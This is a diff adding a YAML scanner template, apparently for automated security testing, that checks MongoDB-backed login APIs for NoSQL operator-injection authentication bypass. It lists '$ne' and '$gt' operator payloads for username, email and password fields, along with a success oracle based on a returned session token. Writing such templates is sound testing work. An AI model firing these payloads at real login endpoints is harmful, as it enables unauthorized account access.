@@ -1,0 +1,35 @@
+id: nosqli-auth-operator
+vuln_class: nosqli
+title: NoSQL auth bypass via operator injection in a login body
+tech_signature:
+  surface:
+  - login
+  - auth
+  - api
+  backend:
+  - mongodb
+  - mongo
+  - nosql
+injection_points:
+- in: json-body
+  field: username|email|password
+payloads:
+- '{"$ne":null}'
+- '{"$gt":""}'
+- '{"username":{"$ne":null},"password":{"$ne":null}}'
+mutations: []
+oracle:
+  type: auth-state-change
+  signal: an operator-injected login returns an authenticated session without valid
+    credentials
+  detect:
+    status_in:
+    - 200
+    token_in_body: true
+severity: high
+impact_class: true
+waf_bypass: false
+chaining: []
+sources:
+- corpus: generic-technique
+  ref: nosql operator injection
